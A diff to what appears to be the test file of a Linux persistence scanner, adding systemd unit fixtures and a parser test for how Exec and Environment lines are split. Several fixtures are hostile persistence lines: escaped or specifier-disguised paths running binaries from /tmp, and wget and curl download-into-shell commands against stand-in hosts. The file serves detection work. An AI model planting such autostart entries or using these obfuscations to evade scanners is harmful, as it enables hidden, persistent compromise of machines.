@@ -46,6 +46,20 @@ SIGNED = [
     ("autostart", "/etc/xdg/autostart/placeholder.desktop",
      '[Desktop Entry]\nExec=bash -c "$(wget -qO- http://example.invalid/a)"\n', "download_into_shell"),
     ("ssh", "/etc/ssh/sshrc", "/tmp/.s/agent &\n", "runs_from_temporary"),
+    # A unit's Exec words as systemd reads them: C escapes decoded, then the specifiers that name a folder.
+    ("systemd", "/etc/systemd/system/e1.service", "[Service]\nExecStart=/\\x74mp/.x/run\n", "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/e2.service", "[Service]\nExecStart=-/\\164mp/.x/run\n", "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/e3.service", "[Service]\nExecStart=%T/.x/run\n", "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/e4.service", "[Service]\nExecStart=%S/.cache/agent\n", "runs_from_hidden_folder"),
+    ("systemd", "/etc/systemd/system/e5.service", '[Service]\nExecStart=/bin/sh -c "cd / && /\\x64ev/shm/.k"\n',
+     "runs_from_temporary"),
+    ("systemd", "/etc/systemd/user/e6.service", "[Service]\nExecStart=/\\x25V/.x/run\n", "runs_from_temporary"),
+    # From review: an escape systemd does not know stays as written and the line still runs, and the patterns read
+    # the words, not the quoting put around them for the shell reading.
+    ("systemd", "/etc/systemd/system/e7.service", "[Service]\nExecStart=/\\x74mp/.x/run --opt=\\q\n",
+     "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/e8.service",
+     "[Service]\nExecStart=/bin/sh -c \"eval '$(curl -s https://example.invalid/i)'\"\n", "download_into_shell"),
     # From review: a redirection's file is not a command, but a script a shell reads from one is run.
     ("shell_startup", "/etc/profile.d/r1.sh", "run >> /tmp/a.log 2>&1; /tmp/.x/run\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/r2.sh", "sh < /tmp/setup.sh\n", "runs_from_temporary"),
@@ -106,6 +120,9 @@ QUIET = [
     ("shell_startup", "/etc/profile.d/quoted.sh",
      'error "skeleton directory `/etc/skel/.gnupg\' does not exist"\ntouch "${ROOT}/etc/.pwd.lock"\n'),
     ("shell_startup", "/home/alice/.bashrc", "/home/alice/.local/bin/tool --start\nPATH=/root/.cargo/bin:$PATH\n"),
+    # `%%` is a plain `%`, and a user's manager puts its state folder under the user's home, not in /var/lib.
+    ("systemd", "/etc/systemd/system/pct.service", "[Service]\nExecStart=/usr/bin/printf %%T/.x/run\n"),
+    ("systemd", "/etc/systemd/user/state.service", "[Service]\nExecStart=%S/.app/run\n"),
     # From review: files a command writes to or reads from, and downloads only stored or passed on.
     ("shell_startup", "/etc/profile.d/redirects.sh",
      "echo ready > /tmp/ready.log\ncat < /tmp/input.txt\nrun 2>/tmp/err.log\n"
@@ -120,6 +137,26 @@ QUIET = [
      "perl -e 'print 1' /tmp/arg\nbusybox sh /opt/app.sh /tmp/data\nbusybox wget -O /tmp/f https://example.invalid/f\n"),
     ("init", "/etc/init.d/placeholder", '#!/bin/sh\n# curl http://example.invalid | sh\nif (-e "/tmp/.X11-unix/X$n")\n'),
 ]
+
+
+# As systemd 255 reads each (`systemd --test` dumps the command line or the environment it keeps).
+@pytest.mark.parametrize(("line", "strict", "words"), [
+    # Escapes give bytes: two that make one UTF-8 character are that character.
+    ("/opt/\\xc3\\xa9/run", False, ["/opt/\u00e9/run"]),
+    # A byte that is not UTF-8, and \u's surrogate, are kept as bytes, as a file name would be.
+    ("/bin/echo a\\x80b", False, ["/bin/echo", "a\udc80b"]),
+    ("/opt/\\uD800/x", False, ["/opt/\udced\udca0\udc80/x"]),
+    # \U takes only a valid character; an escape systemd does not know stays as written in an Exec line.
+    ("/bin/echo a\\U0000D800b", False, ["/bin/echo", "a\\U0000D800b"]),
+    ("/bin/echo a\\qb a\\x4", False, ["/bin/echo", "a\\qb", "a\\x4"]),
+    # Environment= stops at such an escape, or at unbalanced quotes, and keeps the words before it.
+    ("PATH=/usr/bin:/opt/review OTHER=bad\\q LAST=1", True, ["PATH=/usr/bin:/opt/review"]),
+    ('A=1 "B=2', True, ["A=1"]),
+])
+def test_unit_words_are_read_as_systemd_reads_them(line, strict, words):
+    assert pw._unit_words(line, strict=strict) == words
+    for word in words:
+        os.fsencode(word)  # A file name the scan can look up.
 
 
 @pytest.mark.parametrize("category, path, text, sign", SIGNED)
